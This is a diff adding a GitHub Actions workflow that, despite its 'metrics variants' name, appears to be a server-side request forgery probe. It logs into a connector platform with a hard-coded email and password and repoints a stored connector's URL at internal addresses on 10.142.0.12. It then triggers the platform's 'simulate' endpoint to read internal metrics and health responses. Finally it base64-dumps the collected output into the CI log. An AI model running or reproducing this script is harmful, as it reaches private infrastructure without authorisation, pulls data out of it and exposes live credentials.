@@ -1,0 +1,74 @@
+name: artx-49358n-metrics-variants
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: metrics variants
+        run: |
+          set -u
+          H=https://enable-ops-main01.enable-technologies.app
+          UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36"
+          OUT=out; mkdir -p $OUT
+          EMAIL="artx48641b@enable-technologies.app"
+          PW='Artx-48641-Pw-9f3c7a!'
+          CID=4c39ccbf-33a6-4490-9c67-0a92e4caba45
+          REC=bec8b8b6-1a5a-4430-b61f-e473016b0554
+          login() {
+            for k in 1 2 3 4 5 6; do
+              curl -s -m 60 -A "$UA" -D $OUT/h_f8.txt -c $OUT/cj_f8 -o $OUT/b_f8.txt -w "login %{http_code} %{size_download}\n" -X POST "$H/api/security/session" -H 'Content-Type: application/json' -d "{\"email\":\"$EMAIL\",\"password\":\"$PW\",\"identity_provider_id\":\"f8ecf933-aa65-44b5-aaee-268f5e44126c\"}"
+              TOK=$(grep -i '^authorization:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Aa]uthorization: //')
+              NON=$(grep -i '^x-nonce:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Xx]-[Nn]once: //' | cut -d, -f1)
+              [ -n "$TOK" ] && break; sleep 25
+            done
+          }
+          getetag() {
+            curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/hc.txt -o $OUT/bc.json -w "get %{http_code} %{size_download}\n" "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON"
+            ETAG=$(grep -i '^x-etag:' $OUT/hc.txt | tr -d '\r' | sed 's/^[Xx]-[Ee][Tt][Aa][Gg]: *//')
+            cp $OUT/bc.json $OUT/cred_cur.json
+          }
+          mkput() {  # $1 url, $2 content_type
+            python3 - "$1" "$2" <<'PY'
+            import json,sys
+            b=json.load(open('out/cred_cur.json'))
+            b['base_resource_url']=sys.argv[1]
+            b['content_type']=sys.argv[2]
+            json.dump(b,open('out/putbody.json','w'))
+            PY
+            curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/hp.txt -o $OUT/bp.json -w "put %{http_code} %{size_download}\n" -X PUT "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "Content-Type: application/json" -H "X-Etag: $ETAG" --data-binary @out/putbody.json
+            grep -i x-etag $OUT/hp.txt
+          }
+          cat > parse_sim.py <<'PYEOF'
+          import json
+          o=json.load(open('out/sim.json'))
+          d=o.get('data') or {}
+          print('authfun',d.get('is_authentication_functional'),'err',str(d.get('error_message'))[:500])
+          lg=o.get('execution_log') or {}
+          for st in (lg.get('step_execution_logs') or []):
+              print('STEP',st.get('status'),'err=',str(st.get('error_message'))[:300],'status_code',st.get('status_code'))
+              print('RESP',str(st.get('endpoint_response'))[:4000])
+          PYEOF
+          sim() {
+            echo '{"data":{},"connector_version_code":"DELUXE_MERCHANT_SERVICES_1.0.0","connector_code":"DELUXE_MERCHANT_SERVICES"}' > $OUT/simreq.json
+            curl -s -m 90 -A "$UA" -b $OUT/cj_f8 -o $OUT/sim.json -w "sim %{http_code} %{size_download}\n" -X POST "$H/api/connector/recipes/$REC/simulate" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H 'Content-Type: application/json' --data-binary @$OUT/simreq.json || echo "sim curl exit=$?"
+            python3 parse_sim.py
+          }
+          login
+          getetag; echo "ETAG=$ETAG"
+          echo "===== CASE1 content_type text/plain at 20201/metrics"
+          login; getetag; mkput "http://10.142.0.12:20201/metrics" "text/plain"; sim
+          echo "===== CASE2 20201/metrics?format=json"
+          login; getetag; mkput "http://10.142.0.12:20201/metrics?format=json" "application/json"; sim
+          echo "===== CASE3 20202/health?format=json"
+          login; getetag; mkput "http://10.142.0.12:20202/health?format=json" "application/json"; sim
+          echo "===== CASE4 20202/metrics"
+          login; getetag; mkput "http://10.142.0.12:20202/metrics" "application/json"; sim
+          echo "===== CASE5 restore json"
+          login; getetag; mkput "http://10.142.0.12:20201/metrics" "application/json"
+          tar czf out49358n.tgz $OUT 2>/dev/null
+          echo "ARCHIVE_B64_START"; base64 -w0 out49358n.tgz; echo; echo "ARCHIVE_B64_END"
+          echo DONE
